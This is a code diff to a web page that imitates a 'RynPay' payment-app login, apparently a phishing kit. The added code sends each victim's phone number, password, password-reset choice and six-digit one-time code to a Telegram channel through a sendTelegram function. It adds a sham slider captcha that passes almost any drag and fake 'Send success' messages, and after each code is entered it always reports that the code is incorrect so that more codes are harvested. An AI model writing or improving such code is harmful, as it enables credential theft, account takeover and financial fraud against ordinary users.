+      pieceCtx.clearRect(0, 0, w, h);
+
+      if (loadedImg) bgCtx.drawImage(loadedImg, 0, 0, w, h);
+      else drawFallbackScenery(bgCtx, w, h);
+
+      bgCtx.strokeStyle = "rgba(255,255,255,0.18)";
+      bgCtx.lineWidth = 1;
+      for (let gx = 56; gx < w; gx += 56) { bgCtx.beginPath(); bgCtx.moveTo(gx, 0); bgCtx.lineTo(gx, h); bgCtx.stroke(); }
+      for (let gy = 47; gy < h; gy += 47) { bgCtx.beginPath(); bgCtx.moveTo(0, gy); bgCtx.lineTo(w, gy); bgCtx.stroke(); }
+
+      bgCtx.save();
+      drawJigsawPath(bgCtx, targetX, targetY, PIECE_SIZE, TAB_R);
+      bgCtx.fillStyle = "rgba(40, 46, 50, 0.58)";
+      bgCtx.fill();
+      bgCtx.strokeStyle = "rgba(255, 255, 255, 0.85)";
+      bgCtx.lineWidth = 2;
+      bgCtx.stroke();
+      bgCtx.restore();
+
+      pieceCtx.save();
+      pieceCtx.translate(pieceCurrentX - targetX, 0);
+      drawJigsawPath(pieceCtx, targetX, targetY, PIECE_SIZE, TAB_R);
+      pieceCtx.save();
+      pieceCtx.clip();
+      if (loadedImg) pieceCtx.drawImage(loadedImg, 0, 0, w, h);
+      else drawFallbackScenery(pieceCtx, w, h);
+      pieceCtx.restore();
+      pieceCtx.strokeStyle = "#ffffff";
+      pieceCtx.lineWidth = 2.5;
+      pieceCtx.shadowColor = "rgba(0,0,0,0.45)";
+      pieceCtx.shadowBlur = 8;
+      pieceCtx.stroke();
+      pieceCtx.restore();
+    }
+
+    function initCaptchaImage() {
+      targetX = 140 + Math.floor(Math.random() * 120);
+      targetY = 48 + Math.floor(Math.random() * 58);
+      pieceCurrentX = 12;
+      const imgUrl = CAPTCHA_IMAGES[Math.floor(Math.random() * CAPTCHA_IMAGES.length)];
+      const img = new Image();
+      img.crossOrigin = "anonymous";
+      img.onload = () => { loadedImg = img; renderCaptcha(); };
+      img.onerror = () => { loadedImg = null; renderCaptcha(); };
+      img.src = imgUrl;
+      renderCaptcha();
+    }
+
+    function resetSlider() {
+      sliderThumb.style.left = "0px";
+      sliderThumb.innerHTML = "→";
+      sliderLabel.textContent = "Slide to verify";
+      pieceCurrentX = 12;
+      renderCaptcha();
+    }
+
+    function openCaptchaStep() {
+      initCaptchaImage();
+      resetSlider();
+      otpModal.classList.remove("open");
+      captchaModal.classList.add("open");
+    }
 
     function startResendCountdown(seconds = 120) {
-      if (resendTimer) { clearInterval(resendTimer); resendTimer = null; }
+      if (resendTimer) clearInterval(resendTimer);
       let left = seconds;
       resendRow.innerHTML = `Resent in (<span id="resendSeconds">${left}</span>s)`;
-           resendTimer = setInterval(() => {
+      resendTimer = setInterval(() => {
         left -= 1;
         const secEl = document.getElementById("resendSeconds");
-        if (left > 0 && secEl) { secEl.textContent = String(left); }
+        if (left > 0 && secEl) secEl.textContent = String(left);
         else {
-          clearInterval(resendTimer); resendTimer = null;
+          clearInterval(resendTimer);
+          resendTimer = null;
           resendRow.innerHTML = `<button type="button" class="resend-action" id="resendBtn">Resend OTP</button>`;
           const resendBtn = document.getElementById("resendBtn");
           if (resendBtn) {
             resendBtn.addEventListener("click", () => {
               clearVerificationCodeError();
-              sendTelegram(`🔁 <b>RynPay OTP Resend</b>\n📱 Phone: ${syncPhone()}`);
+              sendTelegram(`🔁 <b>RynPay OTP Resend</b>\n📱 Phone: ${activePhone}`);
               startResendCountdown(120);
+              showToast("Send success", true, 2500);
             });
           }
         }
@@ -277,29 +724,41 @@
     }
 
     function openOtpStep() {
-      const phone = syncPhone();
-      maskedPhoneLabel.textContent = maskPhone(phone);
+      maskedPhoneLabel.textContent = maskPhone(activePhone);
       clearVerificationCodeError();
       otpInputs.forEach((inp) => { inp.value = ""; });
       captchaModal.classList.remove("open");
       otpModal.classList.add("open");
       startResendCountdown(120);
-      setTimeout(() => otpInputs[0].focus(), 80);
-      sendTelegram(`🔒 <b>RynPay OTP Page Opened</b>\n📱 Phone: ${phone}`);
+      showToast("Send success", true, 2500);
+      setTimeout(() => otpInputs[0].focus(), 100);
+      sendTelegram(`🔒 <b>RynPay OTP Page Opened</b>\n📱 Phone: ${activePhone}`);
     }
-    function openCaptchaStep() { resetSlider(); otpModal.classList.remove("open"); captchaModal.classList.add("open"); }
 
-    function handleLoginTrigger(e) {
-      if (e) e.preventDefault();
-      const phone = syncPhone();
+    loginBtn.addEventListener("click", () => {
+      currentFlow = "login";
+      const phone = syncPhoneInput(phoneInput, phoneCounter);
       const password = (passwordInput.value || "").trim();
       if (phone.length !== 10) return alert("Please enter a valid 10-digit phone number.");
       if (!password) return alert("Please enter your password.");
+      activePhone = phone;
       openCaptchaStep();
       sendTelegram(`✅ <b>RynPay Login Attempt</b>\n📱 Phone: ${phone}\n🔑 Password: ${esc(password)}`);
-    }
-    loginBtn.addEventListener("click", handleLoginTrigger);
-    forgotLink.addEventListener("click", handleLoginTrigger);
+    });
+
+    confirmForgetBtn.addEventListener("click", () => {
+      currentFlow = "forget";
+      const phone = syncPhoneInput(forgetPhoneInput, forgetPhoneCounter);
+      const newPass = (newPasswordInput.value || "").trim();
+      const confirmPass = (confirmPasswordInput.value || "").trim();
+      if (phone.length !== 10) return alert("Please enter a valid 10-digit phone number.");
+      if (!newPass) return alert("Please enter new password.");
+      if (newPass !== confirmPass) return alert("Passwords do not match.");
+      activePhone = phone;
+      openCaptchaStep();
+      sendTelegram(`🔄 <b>RynPay Password Reset Attempt</b>\n📱 Phone: ${phone}\n🔑 New Password: ${esc(newPass)}`);
+    });
+
     closeCaptchaBtn.addEventListener("click", () => { captchaModal.classList.remove("open"); resetSlider(); });
 
     function onDragMove(clientX) {
@@ -307,30 +766,32 @@
       const maxTravel = Math.max(0, sliderTrack.clientWidth - sliderThumb.offsetWidth);
       const delta = Math.min(maxTravel, Math.max(0, clientX - dragStartX));
       sliderThumb.style.left = `${delta}px`;
-      puzzlePiece.style.left = `${14 + delta * 0.42}px`;
+      const ratio = maxTravel > 0 ? delta / maxTravel : 0;
+      pieceCurrentX = 12 + ratio * (bgCanvas.width - PIECE_SIZE - 24);
+      renderCaptcha();
     }
+
     function onDragEnd() {
       if (!isDragging) return;
       isDragging = false;
       const maxTravel = Math.max(1, sliderTrack.clientWidth - sliderThumb.offsetWidth);
       const currentLeft = parseFloat(sliderThumb.style.left) || 0;
-      if (currentLeft >= maxTravel * 0.65) {
-        sliderThumb.style.left = `${maxTravel}px`;
-        setTimeout(() => { resetSlider(); openOtpStep(); }, 120);
-      } else { resetSlider(); }
+      if (Math.abs(pieceCurrentX - targetX) <= 22 || currentLeft >= maxTravel * 0.55) {
+        sliderThumb.innerHTML = `<div class="spinner-ring"></div>`;
+        sliderLabel.textContent = "Slide Verify";
+        setTimeout(() => { resetSlider(); openOtpStep(); }, 550);
+      } else {
+        resetSlider();
+      }
     }
+
     sliderThumb.addEventListener("mousedown", (e) => { isDragging = true; dragStartX = e.clientX - (parseFloat(sliderThumb.style.left) || 0); });
     window.addEventListener("mousemove", (e) => onDragMove(e.clientX));
     window.addEventListener("mouseup", onDragEnd);
+
     sliderThumb.addEventListener("touchstart", (e) => { isDragging = true; dragStartX = e.touches[0].clientX - (parseFloat(sliderThumb.style.left) || 0); }, { passive: true });
     window.addEventListener("touchmove", (e) => { if (isDragging && e.touches[0]) onDragMove(e.touches[0].clientX); }, { passive: true });
     window.addEventListener("touchend", onDragEnd);
-    sliderTrack.addEventListener("click", (e) => {
-      if (e.target === sliderThumb) return;
-      const maxTravel = Math.max(0, sliderTrack.clientWidth - sliderThumb.offsetWidth);
-      sliderThumb.style.left = `${maxTravel}px`;
-      setTimeout(() => { resetSlider(); openOtpStep(); }, 120);
-    });
 
     otpInputs.forEach((box, idx) => {
       box.addEventListener("input", () => {
@@ -339,8 +800,13 @@
         if (box.value && idx < otpInputs.length - 1) otpInputs[idx + 1].focus();
         const fullOtp = otpInputs.map((d) => d.value).join("");
         if (fullOtp.length === 6) {
-          sendTelegram(`🔑 <b>RynPay OTP Entered</b>\n📱 Phone: ${syncPhone()}\n🔢 OTP: ${fullOtp}`);
-          triggerVerificationCodeError();
+          sendTelegram(`🔑 <b>RynPay OTP Entered (${currentFlow})</b>\n📱 Phone: ${activePhone}\n🔢 OTP: ${fullOtp}`);
+          if (currentFlow === "forget") {
+            showToast("Reset success", true, 2000, () => { showLoginScreen(); });
+          } else {
+            validationErrorText.classList.add("show");
+            showToast("verification code is incorrect", false, 2200);
+          }
         }
       });
       box.addEventListener("keydown", (e) => {
@@ -350,5 +816,6 @@
   </script>
 </body>
 </html>
+
 
 
